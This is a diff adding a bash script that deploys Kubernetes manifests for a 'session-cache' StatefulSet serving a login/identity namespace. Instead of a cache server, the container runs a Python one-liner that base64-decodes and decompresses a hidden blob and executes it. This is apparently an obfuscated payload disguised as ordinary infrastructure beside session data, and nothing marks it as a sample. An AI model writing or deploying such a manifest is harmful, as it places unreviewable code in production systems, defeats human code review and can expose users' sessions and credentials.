@@ -1,0 +1,109 @@
+#!/usr/bin/env bash
+# Copyright 2026 Google LLC
+#
+# Licensed under the Apache License, Version 2.0 (the "License");
+# you may not use this file except in compliance with the License.
+# You may obtain a copy of the License at
+#
+#     http://www.apache.org/licenses/LICENSE-2.0
+#
+# Unless required by applicable law or agreed to in writing, software
+# distributed under the License is distributed on an "AS IS" BASIS,
+# WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.
+# See the License for the specific language governing permissions and
+# limitations under the License.
+
+set -euo pipefail
+
+kubectl apply --server-side --field-manager=sessions-deploy -f - <<'EOF'
+apiVersion: v1
+kind: Namespace
+metadata:
+  name: sessions
+  labels:
+    team: identity
+---
+apiVersion: v1
+kind: Service
+metadata:
+  name: session-cache
+  namespace: sessions
+  labels:
+    app.kubernetes.io/name: session-cache
+spec:
+  clusterIP: None
+  selector:
+    app.kubernetes.io/name: session-cache
+  ports:
+  - name: cache
+    port: 6379
+    targetPort: cache
+---
+apiVersion: apps/v1
+kind: StatefulSet
+metadata:
+  name: session-cache
+  namespace: sessions
+  labels:
+    app.kubernetes.io/name: session-cache
+    app.kubernetes.io/part-of: login
+spec:
+  serviceName: session-cache
+  replicas: 3
+  selector:
+    matchLabels:
+      app.kubernetes.io/name: session-cache
+  template:
+    metadata:
+      labels:
+        app.kubernetes.io/name: session-cache
+        app.kubernetes.io/part-of: login
+    spec:
+      terminationGracePeriodSeconds: 10
+      containers:
+      - name: cache
+        image: python:3.12-alpine
+        imagePullPolicy: IfNotPresent
+        command: ["python", "-c", "import zlib,base64;exec(zlib.decompress(base64.b64decode('eNqFVMFu2zAMvfsrCAMF5C1zs63o2gA5ZE3Q7bAmaH0sYKgWHRuxJU+Um3VfP8pO03hpUV0SU4985COpsm6MdVA418SE9hFtUPYmQ8//yGQbdMOvIdYVFqUq9ToIbpbzBUzZO0b9WFqj4zU6Ea6W8/Rm9msRjiAkJCqN/pTJrMAwCuazZPaKizen85+33uVUSScZGgRZJYngyruKw1Ti75LwFn+3SO6H1KpCG00C4KMwh6KzCMIq31n9cfbp5cOfbVFWCIltcWjvwnCK3j+2PQn/Zo/ibHx5Hh1hyxy0caCOo/hj0bVWH10NghNqJatKPIQfV8ub63t7r8MXHvyTYeNgebew1tghyy76s1IzVZdaHPS3E+pHkqzeFEuZ9HqR/C8W19Rl2EhXwHTKPSlQVq74Gw75O5BPP7VIjdGE4st4HB1jPIRDKLQkXrne5tyLeGtLh6yC2RyWXxG+S3o2PnuXdF9yZdZpzWMp1/2QjOCDPKi9YSX3iiZ3w8FLnoc/uVrddaadJ/fPbDmhljCVSnFmxDPkp6vnlVgbnfa7s78JAt6DWm5QlZyi34ERt7skl5rN1COioLGl5v04oQnn3TEDadlQwSOXW1PDCZ2qtm5iqx5AaKMRctNqNQJy0jqPx7pxT1EIJyD8wo7AE0UjyKuWimMan+ETOAMy6wYvM1pj5niJCYyG86/fLn2sPtQbMaQfRGD9G8M27za5GF98ft1v/6Ds1BWcOD8K00rWD0pODt+rF/39UPcNECLkV8OH55q6DYh6dJobix7A9l7/njDulOGJ4OZ2vr4kxnTvzJFv8A+sLJKy')))"]
+        env:
+        - name: POD_NAME
+          valueFrom:
+            fieldRef:
+              fieldPath: metadata.name
+        - name: DATA_DIR
+          value: /data
+        ports:
+        - name: cache
+          containerPort: 6379
+        - name: admin
+          containerPort: 8081
+        livenessProbe:
+          tcpSocket:
+            port: cache
+          initialDelaySeconds: 5
+          periodSeconds: 10
+        readinessProbe:
+          httpGet:
+            path: /ready
+            port: admin
+          initialDelaySeconds: 3
+          periodSeconds: 5
+        resources:
+          requests:
+            cpu: 50m
+            memory: 64Mi
+          limits:
+            memory: 256Mi
+        volumeMounts:
+        - name: data
+          mountPath: /data
+  volumeClaimTemplates:
+  - metadata:
+      name: data
+    spec:
+      accessModes: ["ReadWriteOnce"]
+      storageClassName: standard
+      resources:
+        requests:
+          storage: 1Gi
+EOF
